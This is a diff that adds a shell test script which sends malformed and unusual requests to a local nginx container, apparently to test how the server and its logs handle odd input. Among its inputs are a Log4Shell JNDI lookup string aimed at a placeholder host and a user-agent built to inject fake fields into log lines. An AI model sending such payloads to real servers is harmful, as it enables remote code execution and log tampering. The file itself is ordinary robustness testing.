@@ -1,0 +1,27 @@
+# piped into the client container: requests nobody sane sends, all of them seen on public servers
+u=http://nginx:83
+g() { curl -s -o /dev/null --max-time 5 --path-as-is --globoff "$@"; }
+for ip in 2001:db8::1 2001:db8:85a3::8a2e:370:7334 ::1 fe80::1 ::ffff:192.0.2.128; do g -H "X-Forwarded-For: $ip" -A 'curl/8 ipv6' "$u/v6?from=$ip"; done
+g -A "$(printf 'bad \377\376\200 utf8')" "$u/invalid-utf8"
+g -A "$(printf '\033[31mred\033[0m \033[2J')" "$u/ansi"
+g -A 'he said "hi" \ and [left] {json:"x"}' -e 'https://ref.example/"q"' "$u/quotes"
+g -A '" 200 0 "-" "injected' "$u/injection"
+g -A '' "$u/no-agent"
+g -A '${jndi:ldap://log4shell.example/a}' "$u/log4shell"
+g "$u/$(printf '\303\244\303\266 with\001control')"
+g -A "$(head -c 7000 /dev/zero | tr '\0' A)" "$u/long-agent"
+g "$u/$(head -c 7900 /dev/zero | tr '\0' b)"
+g "$u/$(head -c 9000 /dev/zero | tr '\0' c)"
+g -X 'PROPFIND' "$u/webdav"; g -X FOO "$u/unknown-method"; g --http1.0 "$u/http10"
+raw() { printf "$1" | nc -w 2 nginx 83 >/dev/null; }
+raw 'GET /http09\r\n'
+raw '\r\n\r\n'
+raw '\026\003\001\000\356\001\000\000\352\003\003\r\n\r\n'
+raw '\000\000\000\000\r\n\r\n'
+raw 'GET / HTTP/9.9\r\n\r\n'
+raw 'GET /no-host HTTP/1.1\r\n\r\n'
+raw 'SSH-2.0-Go\r\n\r\n'
+raw 'CONNECT example.com:443 HTTP/1.1\r\nHost: example.com\r\n\r\n'
+raw 'OPTIONS * HTTP/1.1\r\nHost: x\r\n\r\n'
+raw 'GET http://proxy.example/abs HTTP/1.1\r\nHost: proxy.example\r\n\r\n'
+true
